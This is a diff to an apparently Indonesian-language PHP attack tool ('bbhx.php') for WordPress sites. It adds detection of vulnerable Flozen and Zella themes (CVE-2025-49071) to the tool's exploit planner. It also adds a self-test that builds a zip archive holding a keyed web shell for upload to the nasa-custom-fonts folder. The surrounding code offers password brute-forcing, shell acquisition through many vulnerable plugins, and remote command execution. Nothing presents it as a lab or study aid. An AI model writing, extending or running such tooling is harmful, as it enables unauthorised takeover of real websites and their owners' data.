@@ -29,7 +29,7 @@ function cmd_scan(Http $h, array $opts) {
     $themes = enum_themes($h, $home);
     record('themes', $themes);
     head('THEMES (' . count($themes) . ')');
-    foreach ($themes as $t => $p) dim(sprintf('%-30s %s', $t, $p['version'] ?: '?'));
+    foreach ($themes as $t => $p) dim(sprintf('%-30s %s%s', $t, $p['version'] ?: '?', !empty($p['active']) ? ' (aktif)' : ''));
 
     $users = enum_users($h);
     record('users', $users);
@@ -52,7 +52,7 @@ function cmd_scan(Http $h, array $opts) {
     if ($misc['config_backups']) ok('backup wp-config bocor: ' . implode(', ', $misc['config_backups']));
     else dim('backup wp-config aman');
 
-    $hits = vuln_hits($plugins, $wp['version']);
+    $hits = vuln_hits($plugins, $wp['version'], $themes);
     record('vulns', $hits);
     head('VULN HITS (' . count($hits) . ')');
     if (!$hits) ok('tidak ada kecocokan di DB bawaan');
@@ -66,7 +66,7 @@ function cmd_scan(Http $h, array $opts) {
     dim('php bbhx.php -u ' . $h->base . ' brute -U admin');
     dim('php bbhx.php -u ' . $h->base . ' cmd --cmd "whoami"');
 
-    return ['wp' => $wp, 'plugins' => $plugins, 'themes' => $themes, 'users' => $users, 'uploads' => $uploads, 'misc' => $misc];
+    return ['wp' => $wp, 'plugins' => $plugins, 'themes' => $themes, 'users' => $users, 'uploads' => $uploads, 'misc' => $misc, 'vulns' => $hits];
 }
 
 function cmd_vuln(Http $h, array $opts) {
@@ -74,23 +74,25 @@ function cmd_vuln(Http $h, array $opts) {
     $wp = detect_wordpress($h);
     $home = $wp['home']['body'];
     $plugins = enum_plugins($h, $home);
+    $themes = enum_themes($h, $home);
     $users = enum_users($h);
     $misc = misc_checks($h);
     record('target', $h->base);
     record('wp_version', $wp['version']);
     record('plugins', $plugins);
+    record('themes', $themes);
     record('users', $users);
     record('checks', $misc);
-    info('plugins terdeteksi: ' . count($plugins) . ' | users: ' . count($users));
+    info('plugins terdeteksi: ' . count($plugins) . ' | tema: ' . count($themes) . ' | users: ' . count($users));
 
-    $hits = vuln_hits($plugins, $wp['version']);
+    $hits = vuln_hits($plugins, $wp['version'], $themes);
     record('vuln_hits', $hits);
     head('HIT DB BAWAN (' . count($hits) . ')');
     if (!$hits) ok('bersih terhadap DB bawaan (bukan berarti aman)');
     foreach ($hits as $v) {
         $cve = !empty($v['cve']) ? ' [' . $v['cve'] . ']' : '';
         say(col('[x]', 'm'), sprintf('%s%s — %s (%s)', $v['target'], $cve, $v['title'], $v['type']), 'y');
-        if (!empty($v['unknown_version'])) dim('   versi plugin tidak diketahui -> cek readme.txt-nya manual');
+        if (!empty($v['unknown_version'])) dim('   versi tidak diketahui -> cek style.css / readme.txt manual');
     }
 
     head('TEMUAN UMUM');
@@ -182,7 +184,7 @@ function cmd_shell(Http $h, array $opts) {
     $shell = acquire_shell($h, $opts, $recon);
     if (!$shell) {
         bad('shell belum dapat');
-        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro / forminator / ninja-forms-uploads / activitypub / gravityforms / wp-rocket / locateandfilter / acf-extended / the-events-calendar) ATAU kredensial (-U/-P)');
+        dim('butuh: tema vulnerable (flozen-theme < 1.5.1 / zella-theme < 2.6.3) ATAU plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro / forminator / ninja-forms-uploads / activitypub / gravityforms / wp-rocket / locateandfilter / acf-extended / the-events-calendar) ATAU kredensial (-U/-P)');
         record('shell', null);
         exit(1);
     }
@@ -1166,6 +1168,66 @@ function cmd_selftest() {
         && auto_vector_map()['ics-calendar']['kind'] === 'info' && auto_vector_map()['locateandfilter']['kind'] === 'shell';
     $okAuto ? ok('auto plan OK (vektor vuln_db, filter --only/--skip, alias core/wp2shell, info-only vs shell vector)')
         : bad('auto plan: ' . json_encode([$slugAll, $en($planOnly), $en($planIcs), $en($planSkip)]));
+    // 6f2) tema NasaTheme (Flozen/Zella): vuln_db themes + plan auto + payload zip/URL
+    $thHits = array_column(vuln_hits([], null, [
+        'flozen-theme' => ['version' => '1.3.4'],
+        'zella-theme'  => ['version' => '2.0.7'],
+    ]), 'slug');
+    $thSafe = vuln_hits([], null, [
+        'flozen-theme' => ['version' => '1.5.1'],
+        'zella-theme'  => ['version' => '2.6.3'],
+    ]);
+    $thUnknown = vuln_hits([], null, ['flozen-theme' => ['version' => null]]);
+    $dbThemeSlugs = array_column(vuln_db()['themes'] ?? [], 'slug');
+    $thSync = !array_diff($dbThemeSlugs, probe_theme_slugs()) && count($dbThemeSlugs) === 2;
+    $okThHits = $thSync && in_array('flozen-theme', $thHits, true) && in_array('zella-theme', $thHits, true) && empty($thSafe)
+        && count($thUnknown) === 1 && !empty($thUnknown[0]['unknown_version'])
+        && nasa_font_ver_vuln('flozen-theme', '1.5.0') === true && nasa_font_ver_vuln('flozen-theme', '1.5.1') === false
+        && nasa_font_ver_vuln('zella-theme', '2.6.2') === true && nasa_font_ver_vuln('zella-theme', '2.6.3') === false
+        && nasa_font_ver_vuln('zella-theme', null) === null;
+    $okThHits ? ok('vuln tema: flozen-theme 1.3.4 + zella-theme 2.0.7 kena, 1.5.1/2.6.3 patched, versi null -> unknown_version, probe sync')
+        : bad('vuln tema: ' . json_encode([$thHits, $thSafe, count($thUnknown), $thSync]));
+    $thRecon = ['plugins' => [], 'themes' => [
+        'flozen-theme' => ['version' => '1.3.4', 'active' => true],
+        'zella-theme'  => ['version' => '2.6.3', 'active' => false],
+    ], 'wp' => ['version' => '7.2']];
+    $thHits2 = vuln_hits([], '7.2', $thRecon['themes']);
+    $thPlan = auto_plan($thRecon, $thHits2, ['only' => null, 'skip' => null]);
+    $thPlanSkip = auto_plan($thRecon, $thHits2, ['only' => null, 'skip' => 'flozen-theme']);
+    $thSlugs = array_map(function ($p) { return $p['slug']; }, $thPlan);
+    $thEn = [];
+    foreach ($thPlanSkip as $p) if (!empty($p['enabled'])) $thEn[] = $p['slug'];
+    $thVec = auto_vector_map();
+    $okThPlan = $thSlugs === ['flozen-theme'] && ($thPlan[0]['version'] ?? '') === '1.3.4' && ($thPlan[0]['kind'] ?? '') === 'shell'
+        && $thPlan[0]['cve'] === 'CVE-2025-49071'
+        && $thEn === [] && isset($thVec['flozen-theme'], $thVec['zella-theme'])
+        && auto_slug_allowed('flozen-theme', ['only' => 'flozen-theme', 'skip' => null])
+        && !auto_slug_allowed('flozen-theme', ['only' => 'zella-theme', 'skip' => null])
+        && auto_has_shell_vector($thPlan, ['users' => [], 'pass' => []]) === true;
+    $okThPlan ? ok('auto tema OK (plan flozen-theme 1.3.4 shell CVE-2025-49071, zella 2.6.3 patched gak masuk, --only/--skip, versi batas)')
+        : bad('auto tema: ' . json_encode([$thSlugs, $thEn, $thPlan]));
+    $thZip = nasa_font_zip('bbhx.php', 'bbhxtest1234');
+    $okThZip = is_file($thZip['zip']) && $thZip['dir'] === 'bbhxtest1234' && $thZip['archive'] === 'bbhxtest1234.zip'
+        && $thZip['entry'] === 'bbhx.php' && nasa_font_shell_name('x') === 'x.php'
+        && nasa_font_shell_name('../a b.php') === 'ab.php'
+        && nasa_font_shell_url(new Http('http://x'), 'bbhxabc12345', 'bbhx.php') === 'http://x/wp-content/uploads/nasa-custom-fonts/bbhxabc12345/bbhx.php';
+    if ($okThZip && class_exists('ZipArchive')) {
+        $z = new ZipArchive();
+        $okThZip = ($z->open($thZip['zip']) === true);
+        $zbody = $okThZip ? $z->getFromName('bbhx.php') : false;
+        if ($okThZip) $z->close();
+        if ($zbody !== false) {
+            $fz = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_selftest_nasa.php';
+            file_put_contents($fz, $zbody);
+            $oz = []; $rcz = 1;
+            exec(escapeshellarg(PHP_BINARY) . ' -l ' . escapeshellarg($fz) . ' 2>&1', $oz, $rcz);
+            $okThZip = ($rcz === 0 && has($zbody, 'BBHX_KEY'));
+            @unlink($fz);
+        } else { $okThZip = false; }
+    } else { $okThZip = false; }
+    $okThZip ? ok('nasa-font tema: zip payload (1 entry shell v4, lint bersih) + nama entry/URL uploads/nasa-custom-fonts/<dir>/<shell> OK')
+        : bad('nasa-font zip/url: ' . json_encode($thZip));
+    @unlink($thZip['zip']);
     // 6g) tema output (blood & neon): banner, col on/off, box/head
     $Gc = $G['color']; $Gj = $G['json'];
     $G['color'] = true; $G['json'] = false;
